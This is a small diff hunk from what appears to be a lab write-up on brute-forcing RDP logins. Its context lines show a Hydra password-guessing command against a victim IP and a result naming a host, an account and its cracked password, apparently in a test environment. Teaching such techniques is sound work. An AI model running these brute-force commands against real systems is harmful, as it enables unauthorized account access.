@@ -71,6 +71,7 @@ hydra -t 4 -V -l <Target_Account_Name> -P ~/passwords.txt rdp://<Victim_IP>
 <br>
 
 **Results:**
+
 ![Hydra Command Results](../images/hydra_bruteforce.png)
 * This shows that the host with an IP of `192.168.20.13` and an account name of `test` is confirmed to have `testaccount9` as the password.
 
